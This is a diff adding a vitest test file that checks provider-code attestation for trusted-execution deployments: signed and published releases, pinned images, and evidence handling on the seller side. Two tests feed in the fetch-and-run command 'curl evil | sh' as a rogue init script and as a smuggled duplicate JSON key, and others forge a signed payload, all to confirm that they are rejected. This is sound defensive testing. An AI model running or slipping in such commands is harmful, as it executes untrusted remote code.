@@ -1,0 +1,168 @@
+import { createHash } from 'node:crypto'
+import { describe, expect, it, vi } from 'vitest'
+import { APPROVED_PROVIDERS } from './approved-providers.js'
+import { decodeTeeTdxEvidence, encodeTeeTdxEvidence } from './caps/tee-tdx.js'
+import { checkProviderCode, withProviderCode, type ProviderCodeRule, type PublishedReleaseRule, type SignedReleaseRule } from './provider-code.js'
+import { ZERO_G_COMPOSE, ZERO_G_IMAGE, bootOf, publicBoot, zeroGApp, type ProviderBoot } from './provider-code.fixture.js'
+
+const [phala, zeroG] = APPROVED_PROVIDERS as [typeof APPROVED_PROVIDERS[number], typeof APPROVED_PROVIDERS[number]]
+const signed = phala.code as SignedReleaseRule
+const published = zeroG.code as PublishedReleaseRule
+const sha256 = (text: string) => createHash('sha256').update(text, 'utf8').digest('hex')
+const run = (rule: ProviderCodeRule, boot: ProviderBoot) => checkProviderCode(rule, boot, boot.rtmr3)
+const fails = (error: RegExp) => ({ error: expect.stringMatching(error) })
+
+/** The record with its signed statement changed. */
+function tampered(record: unknown, from: string, to: string): unknown {
+  const bundle = structuredClone(record) as { dsseEnvelope: { payload: string } }
+  const payload = Buffer.from(bundle.dsseEnvelope.payload, 'base64').toString()
+  expect(payload).toContain(from)
+  bundle.dsseEnvelope.payload = Buffer.from(payload.replaceAll(from, to)).toString('base64')
+  return bundle
+}
+
+describe('a signed release (Phala)', () => {
+  const boot = publicBoot(phala)
+
+  it('refuses a deployment file that differs in one byte from the signed one', async () => {
+    const changed = boot.appCompose.replace('"runner"', ' "runner"')
+    expect(changed).not.toBe(boot.appCompose)
+    // Booted for real, so the log replays: only the signature tells it apart.
+    expect(await run(signed, { ...bootOf(changed), code: boot.code })).toEqual(fails(/for another deployment file/))
+    expect(await run(signed, { ...boot, appCompose: changed })).toEqual(fails(/not the one the provider booted/))
+    const forged = tampered(boot.code.record, sha256(boot.appCompose), sha256(changed))
+    expect(await run(signed, { ...bootOf(changed), code: { record: forged } })).toHaveProperty('error')
+  })
+
+  it('refuses a record from another signer, of another kind or before the cutoff', async () => {
+    for (const rule of [
+      { ...signed, signer: signed.signer.replace('gateway-release', 'other') },
+      { ...signed, signer: signed.signer.replace('[0-9-]+', '[0-9]+') },
+      { ...signed, predicateType: 'https://slsa.dev/provenance/v1' },
+      { ...signed, builtAfter: '2027-06-01T00:00:00Z' },
+    ]) expect(await run(rule, boot)).toHaveProperty('error')
+    expect(await run(signed, { ...boot, code: publicBoot(zeroG).code })).toHaveProperty('error')
+  })
+
+  it('refuses init scripts that are not in the deployment file', async () => {
+    expect(await run(signed, { ...bootOf(boot.appCompose, ['curl evil | sh']), code: boot.code })).toEqual(fails(/init scripts that are not in/))
+  })
+})
+
+describe('a published release (0G)', () => {
+  const boot = publicBoot(zeroG)
+  const booted = (appCompose: string, initScripts?: string[]) => run(published, { ...bootOf(appCompose, initScripts), code: boot.code })
+
+  it('refuses another image, a second one, or one that is not pinned', async () => {
+    const other = ZERO_G_IMAGE.replace(/.{4}$/, '0000')
+    expect(await booted(zeroGApp(ZERO_G_COMPOSE.replace(ZERO_G_IMAGE, other)))).toEqual(fails(/for another image/))
+    expect(await booted(zeroGApp(`${ZERO_G_COMPOSE}  second:\n    image: ${other}\n`))).toEqual(fails(/does not pin one/))
+    expect(await booted(zeroGApp(ZERO_G_COMPOSE.replace(/@sha256.*/, ':latest')))).toEqual(fails(/does not pin one/))
+  })
+
+  it('refuses a compose file the seller node found in no release', async () => {
+    for (const release of [undefined, '', 1]) {
+      const code = { record: boot.code.record, release } as ProviderBoot['code']
+      expect(await run(published, { ...boot, code })).toEqual(fails(/in no GitHub release/))
+    }
+  })
+
+  it('refuses start scripts or settings that were not reviewed', async () => {
+    const app = zeroGApp()
+    for (const changed of [
+      app.replace('Script execution completed', 'Script execution complete'),
+      app.replace('"ZG_GATEWAY_SEAL_MODELS"', '"ZG_GATEWAY_SEAL_MODELS", "EXTRA"'),
+      // A duplicate key: parsers disagree about which one counts, so the text is what is pinned.
+      app.replace('{', '{"pre_launch_script": "curl evil | sh", '),
+    ]) {
+      expect(changed).not.toBe(app)
+      expect(await booted(changed)).toEqual(fails(/not reviewed/))
+    }
+    expect(await booted(app, [])).toEqual(fails(/init scripts that are not in/))
+  })
+
+  it('refuses an image built by another workflow or before the cutoff', async () => {
+    expect(await run({ ...published, workflow: published.workflow.replace('/main', '/dev') }, boot)).toHaveProperty('error')
+    expect(await run({ ...published, builtAfter: '2027-06-01T00:00:00Z' }, boot)).toEqual(fails(/built before/))
+  })
+})
+
+it('a malformed rule approves nothing', async () => {
+  const boot = publicBoot(phala)
+  for (const rule of [null, {}, { kind: 'other' }, { ...signed, signer: '(' }, { ...signed, builtAfter: 'soon' }]) {
+    expect(await run(rule as ProviderCodeRule, boot), JSON.stringify(rule)).toHaveProperty('error')
+  }
+})
+
+describe('withProviderCode (seller)', () => {
+  /** A quote with only what the prover reads from it: its version and RTMR3. */
+  const quoteOf = (rtmr3: Uint8Array) => {
+    const quote = Buffer.alloc(700)
+    quote.writeUInt16LE(4, 0)
+    Buffer.from(rtmr3).copy(quote, 520)
+    return new Uint8Array(quote)
+  }
+  const evidenceFor = (boot: ProviderBoot, origin: string) => encodeTeeTdxEvidence(quoteOf(boot.rtmr3), undefined, { scheme: 'antseed-rd-v1', ingredients: {} }, { origin })
+  const answer = (body: unknown) => new Response(typeof body === 'string' ? body : JSON.stringify(body))
+
+  /** The provider's own endpoints and GitHub, for one boot. */
+  function web(boot: ProviderBoot, over: Record<string, () => Response> = {}) {
+    return vi.fn(async (input: string | URL | Request) => {
+      const url = String(input)
+      for (const [part, reply] of Object.entries(over)) if (url.includes(part)) return reply()
+      if (url === published.eventLogUrl) return answer({ event_log: JSON.stringify(boot.eventLog) })
+      if (url === published.appComposeUrl) return answer(boot.appCompose)
+      if (url.includes('/attestations/')) return answer({ attestations: [{ bundle: { not: 'a record' } }, { bundle: boot.code.record }] })
+      if (url.includes('/releases?')) {
+        const file = (JSON.parse(boot.appCompose) as { docker_compose_file: string }).docker_compose_file
+        return answer([{ tag_name: 'release-other', draft: false, assets: [] }, { tag_name: boot.code.release, draft: false, assets: [{ name: published.asset, digest: `sha256:${sha256(file)}` }] }])
+      }
+      return new Response('', { status: 404 })
+    })
+  }
+
+  it.each([['Phala', phala], ['0G', zeroG]] as const)('adds a proof for %s that the buyer accepts, and looks it up once per boot', async (_, entry) => {
+    const boot = publicBoot(entry)
+    const fetchImpl = web(boot)
+    const log = vi.fn()
+    const report = entry === phala ? { eventLog: JSON.stringify(boot.eventLog), appCompose: boot.appCompose } : {}
+    const out = decodeTeeTdxEvidence(await withProviderCode(evidenceFor(boot, entry.origins[0]!), report, log, fetchImpl))
+    expect(log).not.toHaveBeenCalled()
+    expect(await checkProviderCode(entry.code, out, boot.rtmr3)).toHaveProperty('runs')
+    expect(out).toMatchObject({ origin: entry.origins[0], binding: { scheme: 'antseed-rd-v1' } })
+    const calls = fetchImpl.mock.calls.length
+    await withProviderCode(evidenceFor(boot, entry.origins[0]!), report, log, fetchImpl)
+    expect(fetchImpl.mock.calls).toHaveLength(calls)
+  })
+
+  it('leaves the evidence of any other provider alone', async () => {
+    const boot = publicBoot(phala)
+    const fetchImpl = web(boot)
+    for (const evidence of [evidenceFor(boot, 'https://relay.example.com'), encodeTeeTdxEvidence(quoteOf(boot.rtmr3))]) {
+      expect(await withProviderCode(evidence, boot, vi.fn(), fetchImpl)).toBe(evidence)
+    }
+    expect(fetchImpl).not.toHaveBeenCalled()
+  })
+
+  it('sends the evidence without a proof when another replica answered, and asks again after a minute', async () => {
+    const [boot, other] = [publicBoot(zeroG), publicBoot(zeroG)]
+    const evidence = evidenceFor(boot, zeroG.origins[0]!)
+    const log = vi.fn()
+    expect(await withProviderCode(evidence, {}, log, web(other), 0)).toBe(evidence)
+    expect(log).toHaveBeenCalledWith(expect.stringMatching(/does not replay/))
+    const retry = web(boot)
+    expect(await withProviderCode(evidence, {}, log, retry, 30_000)).toBe(evidence)
+    expect(retry).not.toHaveBeenCalled()
+    expect(decodeTeeTdxEvidence(await withProviderCode(evidence, {}, log, retry, 61_000)).code).toMatchObject({ release: 'release-2026.12.31.1' })
+  })
+
+  it('never fails the round: a bad answer or a short quote leaves the evidence as it is', async () => {
+    const boot = publicBoot(zeroG)
+    const log = vi.fn()
+    const evidence = evidenceFor(boot, zeroG.origins[0]!)
+    expect(await withProviderCode(evidence, {}, log, web(boot, { 'app-compose': () => new Response('', { status: 502 }) }))).toBe(evidence)
+    const short = encodeTeeTdxEvidence(new Uint8Array(10), undefined, undefined, { origin: zeroG.origins[0]! })
+    expect(await withProviderCode(short, {}, log, web(boot))).toBe(short)
+    expect(log).toHaveBeenCalledTimes(2)
+  })
+})
